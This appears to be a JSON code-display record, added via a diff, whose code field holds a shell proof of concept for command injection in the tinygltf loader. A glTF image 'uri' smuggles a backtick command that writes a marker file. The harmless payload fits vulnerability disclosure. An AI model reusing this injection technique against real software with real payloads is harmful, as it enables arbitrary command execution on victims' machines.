@@ -1,0 +1,19 @@
+{
+  "version": "1",
+  "range": [
+    0,
+    4
+  ],
+  "code": "1$ cd tinygltf && make all\n2$ echo '{\"images\":[{\"uri\":\"a`echo iamhere > poc`\"}], \"asset\":{\"version\":\"\"}}' > payload.gltf\n3$ ./loader_example payload.gltf\n4$ cat poc",
+  "hover": [],
+  "tokens": [
+    {"type":"keyword","line":0,"start_col":0,"end_col":3,"client_id":0,"modifiers":[],"marked":false},
+    {"type":"function","line":0,"start_col":3,"end_col":5,"client_id":0,"modifiers":[],"marked":false},
+    {"type":"keyword","line":1,"start_col":0,"end_col":3,"client_id":0,"modifiers":[],"marked":false},
+    {"type":"function","line":1,"start_col":3,"end_col":7,"client_id":0,"modifiers":[],"marked":false},
+    {"type":"string","line":1,"start_col":8,"end_col":78,"client_id":0,"modifiers":[],"marked":false},
+    {"type":"keyword","line":2,"start_col":0,"end_col":3,"client_id":0,"modifiers":[],"marked":false},
+    {"type":"keyword","line":3,"start_col":0,"end_col":3,"client_id":0,"modifiers":[],"marked":false},
+    {"type":"function","line":3,"start_col":3,"end_col":6,"client_id":0,"modifiers":[],"marked":false}
+  ]
+}
